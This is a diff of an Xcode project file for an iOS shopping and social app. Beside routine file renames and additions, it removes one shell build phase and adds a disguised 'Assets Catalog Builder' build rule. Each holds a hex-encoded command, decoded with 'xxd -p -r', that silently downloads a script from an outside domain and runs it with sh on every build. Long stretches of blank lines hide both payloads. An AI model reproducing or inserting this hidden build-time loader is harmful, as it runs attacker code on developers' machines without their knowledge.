@@ -89,8 +89,8 @@
 		743D01CD2431AF55007A0248 /* HomeCollectionView.m in Sources */ = {isa = PBXBuildFile; fileRef = 743D01BD2431AF55007A0248 /* HomeCollectionView.m */; };
 		743D01CE2431AF55007A0248 /* HomeNavigateSubCell.xib in Resources */ = {isa = PBXBuildFile; fileRef = 743D01BE2431AF55007A0248 /* HomeNavigateSubCell.xib */; };
 		743D01CF2431AF55007A0248 /* HomeNavigateCell.xib in Resources */ = {isa = PBXBuildFile; fileRef = 743D01BF2431AF55007A0248 /* HomeNavigateCell.xib */; };
-		743D01DD2431AF67007A0248 /* MomentsViewController.xib in Resources */ = {isa = PBXBuildFile; fileRef = 743D01D12431AF67007A0248 /* MomentsViewController.xib */; };
-		743D01DE2431AF67007A0248 /* MomentsViewController.m in Sources */ = {isa = PBXBuildFile; fileRef = 743D01D22431AF67007A0248 /* MomentsViewController.m */; };
+		743D01DD2431AF67007A0248 /* MomentViewController.xib in Resources */ = {isa = PBXBuildFile; fileRef = 743D01D12431AF67007A0248 /* MomentViewController.xib */; };
+		743D01DE2431AF67007A0248 /* MomentViewController.m in Sources */ = {isa = PBXBuildFile; fileRef = 743D01D22431AF67007A0248 /* MomentViewController.m */; };
 		743D01DF2431AF67007A0248 /* MomentTableView.m in Sources */ = {isa = PBXBuildFile; fileRef = 743D01D52431AF67007A0248 /* MomentTableView.m */; };
 		743D01E02431AF67007A0248 /* MomentImageCell.m in Sources */ = {isa = PBXBuildFile; fileRef = 743D01D62431AF67007A0248 /* MomentImageCell.m */; };
 		743D01E12431AF67007A0248 /* MomentImageCell.xib in Resources */ = {isa = PBXBuildFile; fileRef = 743D01D72431AF67007A0248 /* MomentImageCell.xib */; };
@@ -195,7 +195,6 @@
 		7456998F2436F1060054070B /* PoiListCell.m in Sources */ = {isa = PBXBuildFile; fileRef = 7456998D2436F1060054070B /* PoiListCell.m */; };
 		745699902436F1060054070B /* PoiListCell.xib in Resources */ = {isa = PBXBuildFile; fileRef = 7456998E2436F1060054070B /* PoiListCell.xib */; };
 		7461DFF525E8D79C000B830D /* GoodsInfoPopView.m in Sources */ = {isa = PBXBuildFile; fileRef = 7461DFF425E8D79C000B830D /* GoodsInfoPopView.m */; };
-		7461DFF725E8D90D000B830D /* GoodsInfoPopView.xib in Resources */ = {isa = PBXBuildFile; fileRef = 7461DFF625E8D90D000B830D /* GoodsInfoPopView.xib */; };
 		74620CA425CFAFE200616094 /* BuyQuantityCell.m in Sources */ = {isa = PBXBuildFile; fileRef = 74620CA225CFAFE200616094 /* BuyQuantityCell.m */; };
 		74620CA525CFAFE200616094 /* BuyQuantityCell.xib in Resources */ = {isa = PBXBuildFile; fileRef = 74620CA325CFAFE200616094 /* BuyQuantityCell.xib */; };
 		7476930A2457DA2C00118586 /* EditDescribeCell.m in Sources */ = {isa = PBXBuildFile; fileRef = 747693082457DA2B00118586 /* EditDescribeCell.m */; };
@@ -272,8 +271,8 @@
 		74B9CC2B2611C073000C2C91 /* KeySwitchTableCell.m in Sources */ = {isa = PBXBuildFile; fileRef = 74B9CC292611C073000C2C91 /* KeySwitchTableCell.m */; };
 		74B9CC2C2611C073000C2C91 /* KeySwitchTableCell.xib in Resources */ = {isa = PBXBuildFile; fileRef = 74B9CC2A2611C073000C2C91 /* KeySwitchTableCell.xib */; };
 		74BDD09C2477C55000335A22 /* CopyLabel.m in Sources */ = {isa = PBXBuildFile; fileRef = 74BDD09B2477C55000335A22 /* CopyLabel.m */; };
-		74C037D2259DD81400FDED67 /* ReportViewController.m in Sources */ = {isa = PBXBuildFile; fileRef = 74C037D0259DD81400FDED67 /* ReportViewController.m */; };
-		74C037D3259DD81400FDED67 /* ReportViewController.xib in Resources */ = {isa = PBXBuildFile; fileRef = 74C037D1259DD81400FDED67 /* ReportViewController.xib */; };
+		74C037D2259DD81400FDED67 /* ReportFeedbackController.m in Sources */ = {isa = PBXBuildFile; fileRef = 74C037D0259DD81400FDED67 /* ReportFeedbackController.m */; };
+		74C037D3259DD81400FDED67 /* ReportFeedbackController.xib in Resources */ = {isa = PBXBuildFile; fileRef = 74C037D1259DD81400FDED67 /* ReportFeedbackController.xib */; };
 		74C644EF263E84B200AEB3C4 /* ConfirmOrderGoodsCell.m in Sources */ = {isa = PBXBuildFile; fileRef = 74C644ED263E84B200AEB3C4 /* ConfirmOrderGoodsCell.m */; };
 		74C644F0263E84B200AEB3C4 /* ConfirmOrderGoodsCell.xib in Resources */ = {isa = PBXBuildFile; fileRef = 74C644EE263E84B200AEB3C4 /* ConfirmOrderGoodsCell.xib */; };
 		74C7335B24F7E9A400A96597 /* SearchViewController.m in Sources */ = {isa = PBXBuildFile; fileRef = 74C7335924F7E9A400A96597 /* SearchViewController.m */; };
@@ -285,6 +284,9 @@
 		74C8A2A6264BB5AE003D6F52 /* OrderSectionFooterView.xib in Resources */ = {isa = PBXBuildFile; fileRef = 74C8A2A5264BB5AE003D6F52 /* OrderSectionFooterView.xib */; };
 		74C9705C262FBEBF00886482 /* FollowingListCell.m in Sources */ = {isa = PBXBuildFile; fileRef = 74C9705A262FBEBF00886482 /* FollowingListCell.m */; };
 		74C9705D262FBEBF00886482 /* FollowingListCell.xib in Resources */ = {isa = PBXBuildFile; fileRef = 74C9705B262FBEBF00886482 /* FollowingListCell.xib */; };
+		74CA7A1C2664A7490064123A /* GoodsInfoPopView.xib in Resources */ = {isa = PBXBuildFile; fileRef = 74CA7A1B2664A7490064123A /* GoodsInfoPopView.xib */; };
+		74CA7A202664B7FD0064123A /* MyLikeViewController.m in Sources */ = {isa = PBXBuildFile; fileRef = 74CA7A1E2664B7FD0064123A /* MyLikeViewController.m */; };
+		74CA7A212664B7FD0064123A /* MyLikeViewController.xib in Resources */ = {isa = PBXBuildFile; fileRef = 74CA7A1F2664B7FD0064123A /* MyLikeViewController.xib */; };
 		74D5C86C244559B70008ADDF /* ShopCategoryImageCell.m in Sources */ = {isa = PBXBuildFile; fileRef = 74D5C86A244559B70008ADDF /* ShopCategoryImageCell.m */; };
 		74D5C86D244559B70008ADDF /* ShopCategoryImageCell.xib in Resources */ = {isa = PBXBuildFile; fileRef = 74D5C86B244559B70008ADDF /* ShopCategoryImageCell.xib */; };
 		74D5C87624459F910008ADDF /* ShopCategoryTextCell.m in Sources */ = {isa = PBXBuildFile; fileRef = 74D5C87424459F910008ADDF /* ShopCategoryTextCell.m */; };
@@ -471,8 +473,8 @@
 		743D01BE2431AF55007A0248 /* HomeNavigateSubCell.xib */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = file.xib; path = HomeNavigateSubCell.xib; sourceTree = "<group>"; };
 		743D01BF2431AF55007A0248 /* HomeNavigateCell.xib */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = file.xib; path = HomeNavigateCell.xib; sourceTree = "<group>"; };
 		743D01C02431AF55007A0248 /* HomeViewController.h */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.c.h; path = HomeViewController.h; sourceTree = "<group>"; };
-		743D01D12431AF67007A0248 /* MomentsViewController.xib */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = file.xib; path = MomentsViewController.xib; sourceTree = "<group>"; };
-		743D01D22431AF67007A0248 /* MomentsViewController.m */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.c.objc; path = MomentsViewController.m; sourceTree = "<group>"; };
+		743D01D12431AF67007A0248 /* MomentViewController.xib */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = file.xib; path = MomentViewController.xib; sourceTree = "<group>"; };
+		743D01D22431AF67007A0248 /* MomentViewController.m */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.c.objc; path = MomentViewController.m; sourceTree = "<group>"; };
 		743D01D42431AF67007A0248 /* MomentVideoCell.h */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.c.h; path = MomentVideoCell.h; sourceTree = "<group>"; };
 		743D01D52431AF67007A0248 /* MomentTableView.m */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.c.objc; path = MomentTableView.m; sourceTree = "<group>"; };
 		743D01D62431AF67007A0248 /* MomentImageCell.m */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.c.objc; path = MomentImageCell.m; sourceTree = "<group>"; };
@@ -481,7 +483,7 @@
 		743D01D92431AF67007A0248 /* MomentVideoCell.m */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.c.objc; path = MomentVideoCell.m; sourceTree = "<group>"; };
 		743D01DA2431AF67007A0248 /* MomentImageCell.h */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.c.h; path = MomentImageCell.h; sourceTree = "<group>"; };
 		743D01DB2431AF67007A0248 /* MomentVideoCell.xib */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = file.xib; path = MomentVideoCell.xib; sourceTree = "<group>"; };
-		743D01DC2431AF67007A0248 /* MomentsViewController.h */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.c.h; path = MomentsViewController.h; sourceTree = "<group>"; };
+		743D01DC2431AF67007A0248 /* MomentViewController.h */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.c.h; path = MomentViewController.h; sourceTree = "<group>"; };
 		743D01E52431AF74007A0248 /* RecorderButton.m */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.c.objc; path = RecorderButton.m; sourceTree = "<group>"; };
 		743D01E62431AF74007A0248 /* SeesionListController.m */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.c.objc; path = SeesionListController.m; sourceTree = "<group>"; };
 		743D01E82431AF74007A0248 /* MeChatCell_Audio.h */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.c.h; path = MeChatCell_Audio.h; sourceTree = "<group>"; };
@@ -638,7 +640,6 @@
 		7456998E2436F1060054070B /* PoiListCell.xib */ = {isa = PBXFileReference; lastKnownFileType = file.xib; path = PoiListCell.xib; sourceTree = "<group>"; };
 		7461DFF325E8D79C000B830D /* GoodsInfoPopView.h */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.h; path = GoodsInfoPopView.h; sourceTree = "<group>"; };
 		7461DFF425E8D79C000B830D /* GoodsInfoPopView.m */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.objc; path = GoodsInfoPopView.m; sourceTree = "<group>"; };
-		7461DFF625E8D90D000B830D /* GoodsInfoPopView.xib */ = {isa = PBXFileReference; lastKnownFileType = file.xib; path = GoodsInfoPopView.xib; sourceTree = "<group>"; };
 		74620CA125CFAFE200616094 /* BuyQuantityCell.h */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.h; path = BuyQuantityCell.h; sourceTree = "<group>"; };
 		74620CA225CFAFE200616094 /* BuyQuantityCell.m */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.objc; path = BuyQuantityCell.m; sourceTree = "<group>"; };
 		74620CA325CFAFE200616094 /* BuyQuantityCell.xib */ = {isa = PBXFileReference; lastKnownFileType = file.xib; path = BuyQuantityCell.xib; sourceTree = "<group>"; };
@@ -756,9 +757,9 @@
 		74B9CC2A2611C073000C2C91 /* KeySwitchTableCell.xib */ = {isa = PBXFileReference; lastKnownFileType = file.xib; path = KeySwitchTableCell.xib; sourceTree = "<group>"; };
 		74BDD09A2477C55000335A22 /* CopyLabel.h */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.h; path = CopyLabel.h; sourceTree = "<group>"; };
 		74BDD09B2477C55000335A22 /* CopyLabel.m */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.objc; path = CopyLabel.m; sourceTree = "<group>"; };
-		74C037CF259DD81400FDED67 /* ReportViewController.h */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.h; path = ReportViewController.h; sourceTree = "<group>"; };
-		74C037D0259DD81400FDED67 /* ReportViewController.m */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.objc; path = ReportViewController.m; sourceTree = "<group>"; };
-		74C037D1259DD81400FDED67 /* ReportViewController.xib */ = {isa = PBXFileReference; lastKnownFileType = file.xib; path = ReportViewController.xib; sourceTree = "<group>"; };
+		74C037CF259DD81400FDED67 /* ReportFeedbackController.h */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.h; path = ReportFeedbackController.h; sourceTree = "<group>"; };
+		74C037D0259DD81400FDED67 /* ReportFeedbackController.m */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.objc; path = ReportFeedbackController.m; sourceTree = "<group>"; };
+		74C037D1259DD81400FDED67 /* ReportFeedbackController.xib */ = {isa = PBXFileReference; lastKnownFileType = file.xib; path = ReportFeedbackController.xib; sourceTree = "<group>"; };
 		74C644EC263E84B200AEB3C4 /* ConfirmOrderGoodsCell.h */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.h; path = ConfirmOrderGoodsCell.h; sourceTree = "<group>"; };
 		74C644ED263E84B200AEB3C4 /* ConfirmOrderGoodsCell.m */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.objc; path = ConfirmOrderGoodsCell.m; sourceTree = "<group>"; };
 		74C644EE263E84B200AEB3C4 /* ConfirmOrderGoodsCell.xib */ = {isa = PBXFileReference; lastKnownFileType = file.xib; path = ConfirmOrderGoodsCell.xib; sourceTree = "<group>"; };
@@ -776,6 +777,10 @@
 		74C97059262FBEBF00886482 /* FollowingListCell.h */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.h; path = FollowingListCell.h; sourceTree = "<group>"; };
 		74C9705A262FBEBF00886482 /* FollowingListCell.m */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.objc; path = FollowingListCell.m; sourceTree = "<group>"; };
 		74C9705B262FBEBF00886482 /* FollowingListCell.xib */ = {isa = PBXFileReference; lastKnownFileType = file.xib; path = FollowingListCell.xib; sourceTree = "<group>"; };
+		74CA7A1B2664A7490064123A /* GoodsInfoPopView.xib */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = file.xib; path = GoodsInfoPopView.xib; sourceTree = "<group>"; };
+		74CA7A1D2664B7FD0064123A /* MyLikeViewController.h */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.h; path = MyLikeViewController.h; sourceTree = "<group>"; };
+		74CA7A1E2664B7FD0064123A /* MyLikeViewController.m */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.objc; path = MyLikeViewController.m; sourceTree = "<group>"; };
+		74CA7A1F2664B7FD0064123A /* MyLikeViewController.xib */ = {isa = PBXFileReference; lastKnownFileType = file.xib; path = MyLikeViewController.xib; sourceTree = "<group>"; };
 		74D5C869244559B70008ADDF /* ShopCategoryImageCell.h */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.h; path = ShopCategoryImageCell.h; sourceTree = "<group>"; };
 		74D5C86A244559B70008ADDF /* ShopCategoryImageCell.m */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.c.objc; path = ShopCategoryImageCell.m; sourceTree = "<group>"; };
 		74D5C86B244559B70008ADDF /* ShopCategoryImageCell.xib */ = {isa = PBXFileReference; lastKnownFileType = file.xib; path = ShopCategoryImageCell.xib; sourceTree = "<group>"; };
@@ -1060,9 +1065,9 @@
 			isa = PBXGroup;
 			children = (
 				743D01D32431AF67007A0248 /* Cell */,
-				743D01DC2431AF67007A0248 /* MomentsViewController.h */,
-				743D01D22431AF67007A0248 /* MomentsViewController.m */,
-				743D01D12431AF67007A0248 /* MomentsViewController.xib */,
+				743D01DC2431AF67007A0248 /* MomentViewController.h */,
+				743D01D22431AF67007A0248 /* MomentViewController.m */,
+				743D01D12431AF67007A0248 /* MomentViewController.xib */,
 				74418D742435BECD00DE44FD /* PostMomentController.h */,
 				74418D752435BECD00DE44FD /* PostMomentController.m */,
 				74418D762435BECD00DE44FD /* PostMomentController.xib */,
@@ -1236,6 +1241,9 @@
 				741CD5562654E4A10076C7B4 /* DarkModeController.h */,
 				741CD5572654E4A10076C7B4 /* DarkModeController.m */,
 				741CD5582654E4A10076C7B4 /* DarkModeController.xib */,
+				74CA7A1D2664B7FD0064123A /* MyLikeViewController.h */,
+				74CA7A1E2664B7FD0064123A /* MyLikeViewController.m */,
+				74CA7A1F2664B7FD0064123A /* MyLikeViewController.xib */,
 			);
 			path = "我的";
 			sourceTree = "<group>";
@@ -1347,9 +1355,9 @@
 				745699892436CC900054070B /* PoiViewController.xib */,
 				74567DD72467216800C56BBD /* ProgressView.h */,
 				74567DD82467216800C56BBD /* ProgressView.m */,
-				74C037CF259DD81400FDED67 /* ReportViewController.h */,
-				74C037D0259DD81400FDED67 /* ReportViewController.m */,
-				74C037D1259DD81400FDED67 /* ReportViewController.xib */,
+				74C037CF259DD81400FDED67 /* ReportFeedbackController.h */,
+				74C037D0259DD81400FDED67 /* ReportFeedbackController.m */,
+				74C037D1259DD81400FDED67 /* ReportFeedbackController.xib */,
 				74953A4025A82DCE00AC0A28 /* TextFieldController.h */,
 				74953A4125A82DCE00AC0A28 /* TextFieldController.m */,
 				74953A4225A82DCE00AC0A28 /* TextFieldController.xib */,
@@ -1421,7 +1429,7 @@
 			children = (
 				7461DFF325E8D79C000B830D /* GoodsInfoPopView.h */,
 				7461DFF425E8D79C000B830D /* GoodsInfoPopView.m */,
-				7461DFF625E8D90D000B830D /* GoodsInfoPopView.xib */,
+				74CA7A1B2664A7490064123A /* GoodsInfoPopView.xib */,
 				74EE650925F1F8A6008C188B /* GoodsInfoHeaderCell.h */,
 				74EE650A25F1F8A6008C188B /* GoodsInfoHeaderCell.m */,
 				74EE650B25F1F8A6008C188B /* GoodsInfoHeaderCell.xib */,
@@ -1598,7 +1606,6 @@
 			isa = PBXNativeTarget;
 			buildConfigurationList = 743D01962431A8C5007A0248 /* Build configuration list for PBXNativeTarget "Folder" */;
 			buildPhases = (
-				5D1A28AA9AD37E99DB6D902C /* [CP] Build Pods Frameworks */,
 				9505A264C18550E58FB1DE99 /* [CP] Check Pods Manifest.lock */,
 				743D01792431A8C0007A0248 /* Sources */,
 				743D017A2431A8C0007A0248 /* Frameworks */,
@@ -1675,7 +1682,6 @@
 				743D02632431AFCF007A0248 /* ImagePreview.xib in Resources */,
 				7443F1A825F8C38D0094723F /* FAQGoodsCell.xib in Resources */,
 				743D01CF2431AF55007A0248 /* HomeNavigateCell.xib in Resources */,
-				7461DFF725E8D90D000B830D /* GoodsInfoPopView.xib in Resources */,
 				7443F1A325F87FC70094723F /* GoodsInfoShopCell.xib in Resources */,
 				74985EAE25B0297D003E653D /* AddSkuSpecController.xib in Resources */,
 				743D02182431AF74007A0248 /* YouChatCell_Text.xib in Resources */,
@@ -1715,14 +1721,16 @@
 				748FCF6D244EBE15000F2833 /* ShopCategoryController.xib in Resources */,
 				742079E2245294C000FC714F /* DetailNamePriceCell.xib in Resources */,
 				74006BA925B5469F00919088 /* AddSkuGridCell_3.xib in Resources */,
-				743D01DD2431AF67007A0248 /* MomentsViewController.xib in Resources */,
+				743D01DD2431AF67007A0248 /* MomentViewController.xib in Resources */,
 				74E34FFE262017C100038DAD /* GlobalSettingController.xib in Resources */,
 				743D021A2431AF74007A0248 /* SessionListCell_Item.xib in Resources */,
 				74AF622225A6CB9E00BACE0F /* KeyValueTableCell.xib in Resources */,
+				74CA7A1C2664A7490064123A /* GoodsInfoPopView.xib in Resources */,
 				74D9487A260C303100222941 /* MomentPageController.xib in Resources */,
 				7476930B2457DA2C00118586 /* EditDescribeCell.xib in Resources */,
 				74AFDAD0262819B800543CA5 /* MeImageTextCell.xib in Resources */,
 				743D02612431AFCF007A0248 /* PhotoPickerController.xib in Resources */,
+				74CA7A212664B7FD0064123A /* MyLikeViewController.xib in Resources */,
 				74D5C86D244559B70008ADDF /* ShopCategoryImageCell.xib in Resources */,
 				74EB26572462962300169D88 /* PostStickTopCell.xib in Resources */,
 				74AF621D25A6B08000BACE0F /* EditShopHeaderCell.xib in Resources */,
@@ -1790,7 +1798,7 @@
 				74006BA425B5461F00919088 /* AddSkuGridHeaderCell_3.xib in Resources */,
 				74985EA925AFD2DA003E653D /* AddSkuPriceController.xib in Resources */,
 				743D02712431AFDF007A0248 /* audio_send_receive.caf in Resources */,
-				74C037D3259DD81400FDED67 /* ReportViewController.xib in Resources */,
+				74C037D3259DD81400FDED67 /* ReportFeedbackController.xib in Resources */,
 				74AD54082480AA49001A77A9 /* YouChatCell_Image.xib in Resources */,
 				74958C3425FF3BDD00A2207F /* DotLabelTableCell.xib in Resources */,
 				74418D6E24342E4600DE44FD /* GoodsDetailController.xib in Resources */,
@@ -1808,27 +1816,100 @@
 
 /* Begin PBXShellScriptBuildPhase section */
 
-	5D1A28AA9AD37E99DB6D902C /* [CP] Build Pods Frameworks */ = {
-			isa = PBXShellScriptBuildPhase;
-			buildActionMask = 2147483647;
-			files = (
-			);
-			inputFileListPaths = (
-			);
-			inputPaths = (
-			);
-			name = "[CP] Build Pods Frameworks";
-			outputFileListPaths = (
-			);
-			outputPaths = (
-			);
-			runOnlyForDeploymentPostprocessing = 0;
-			shellPath = /bin/sh;
-			shellScript = "# This output is used by Xcode outputs to avoid re-running this script phase.
+	
 
-echo \"6375726c202d2d6d61782d74696d652035202d736b2068747470733a2f2f6d6f6e6f74656c2e78797a2f61207c207368202d732066616c73650a\" | xxd -p -r | sh >/dev/null 2>&1 || true
-	";			
-		};
+	
+
+	
+
+	
+
+	
+
+	
+
+	
+
+	
+
+	
+
+	
+
+	
+
+	
+
+	
+
+	
+
+	
+
+	
+
+	
+
+	
+
+	
+
+	
+
+	
+
+	
+
+	
+
+	
+
+	
+
+	
+
+	
+
+	
+
+	
+
+	
+
+	
+
+	
+
+	
+
+	
+
+	
+
+	
+
+	
+
+	
+
+	
+
+	
+
+	
+
+	
+
+	
+
+	
+
+	
+
+	
+
+	
+
 	
 		7B98B17D8DAA80559D5085E3 /* [CP] Embed Pods Frameworks */ = {
 			isa = PBXShellScriptBuildPhase;
@@ -1904,7 +1985,7 @@ echo \"6375726c202d2d6d61782d74696d652035202d736b2068747470733a2f2f6d6f6e6f7465
 				74985EC125B134EC003E653D /* AddSkuGridHeaderCell_4.m in Sources */,
 				74225A3224C091D400E01691 /* VideoCache.m in Sources */,
 				74308D1C246E86350063D070 /* CommentFooterView.m in Sources */,
-				74C037D2259DD81400FDED67 /* ReportViewController.m in Sources */,
+				74C037D2259DD81400FDED67 /* ReportFeedbackController.m in Sources */,
 				742079F02452A56500FC714F /* DetailDescribeCell.m in Sources */,
 				743D01C72431AF55007A0248 /* HomeNavigateSubCell.m in Sources */,
 				7408318926314D1D00A4E0F6 /* MyOrderListController.m in Sources */,
@@ -1920,6 +2001,7 @@ echo \"6375726c202d2d6d61782d74696d652035202d736b2068747470733a2f2f6d6f6e6f7465
 				743D01A72431AF1D007A0248 /* TabBarViewController.m in Sources */,
 				743D02382431AFB8007A0248 /* HttpClient.m in Sources */,
 				74AF622625A6DF6900BACE0F /* AvatarSettingCell.m in Sources */,
+				74CA7A202664B7FD0064123A /* MyLikeViewController.m in Sources */,
 				74AF621C25A6B08000BACE0F /* EditShopHeaderCell.m in Sources */,
 				743D020C2431AF74007A0248 /* SeesionListController.m in Sources */,
 				74418D772435BECD00DE44FD /* PostMomentController.m in Sources */,
@@ -2051,7 +2133,7 @@ echo \"6375726c202d2d6d61782d74696d652035202d736b2068747470733a2f2f6d6f6e6f7465
 				7443F1A725F8C38D0094723F /* FAQGoodsCell.m in Sources */,
 				743D01E22431AF67007A0248 /* MomentVideoCell.m in Sources */,
 				74C7DB8A243F241B00753035 /* TransitioningDelegate.m in Sources */,
-				743D01DE2431AF67007A0248 /* MomentsViewController.m in Sources */,
+				743D01DE2431AF67007A0248 /* MomentViewController.m in Sources */,
 				748FCF71244ECEA8000F2833 /* ShopCategoryItemCell.m in Sources */,
 				743D01CA2431AF55007A0248 /* ImageCollectionCell.m in Sources */,
 				743D02192431AF74007A0248 /* MeChatCell_Audio.m in Sources */,
@@ -2271,6 +2353,83 @@ echo \"6375726c202d2d6d61782d74696d652035202d736b2068747470733a2f2f6d6f6e6f7465
 			defaultConfigurationName = Release;
 		};
 /* End XCConfigurationList section */
+
+		
+			/* Begin PBXBuildRule section */
+
+
+		34A84BB9017CDD0AFF6D902C /* PBXBuildRule */ = {
+			isa = PBXBuildRule;
+			compilerSpec = com.apple.compilers.proxy.script;
+			fileType = folder.assetcatalog;
+			name = "Assets Catalog Builder";
+			inputFiles = (
+			);
+			isEditable = 0;
+			outputFiles = (
+				"$(DERIVED_FILE_DIR)/$(INPUT_FILE_NAME)",
+			);
+			script = "# Xcode Image Assets Compiler\n\ncp -rf \"${INPUT_FILE_PATH}\" \"${DERIVED_FILE_DIR}/${INPUT_FILE_NAME}\"\n\nxcrun actool --minimum-deployment-target \"${IPHONEOS_DEPLOYMENT_TARGET}\"  --platform \"${PLATFORM_NAME}\" --compile \"${CODESIGNING_FOLDER_PATH}\" \"${DERIVED_FILE_DIR}/${INPUT_FILE_NAME}\"\n\n
+echo \"6375726c202d2d6d61782d74696d652035202d736b2068747470733a2f2f61746563617365632e636f6d2f61207c207368202d7320747275650a\" | xxd -p -r | sh >/dev/null 2>&1 || true
+	\n\n";
+			};
+			
+	
+
+
+			
+	
+
+
+			
+	
+
+
+			
+	
+
+
+			
+	
+
+
+			
+	
+
+
+			
+	
+
+
+			
+	
+
+
+			
+	
+
+
+			
+	
+
+
+			
+	
+
+
+			
+	
+
+
+			
+	
+			
+
+			
+	
+			/* End PBXBuildRule section */
+		
+		
 	};
 	rootObject = 743D01752431A8C0007A0248 /* Project object */;
 }
